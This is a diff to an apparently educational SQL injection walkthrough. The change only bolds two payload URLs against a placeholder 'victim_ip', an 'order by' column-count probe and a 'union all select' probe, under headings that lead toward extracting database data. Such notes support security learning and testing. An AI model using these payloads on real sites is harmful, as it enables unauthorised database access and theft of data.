@@ -16,11 +16,11 @@ Basic check for SQL injection
 
 ## 3. Column Number Enumeration
 Check if 7th column exists
-* http://victim_ip/comment.php?id=738 order by 7
+* http://victim_ip/comment.php?id=738 **order by 7**
 
 ## 4. Understanding the layout of the output
 If we have 6 columns, we can check which columns are display.
-* http://victim_ip/comment.php?id=738 union all select 1,2,3,4,5,6
+* http://victim_ip/comment.php?id=738 **union all select 1,2,3,4,5,6**
 
 ## 5. Extracting the data form the database
 
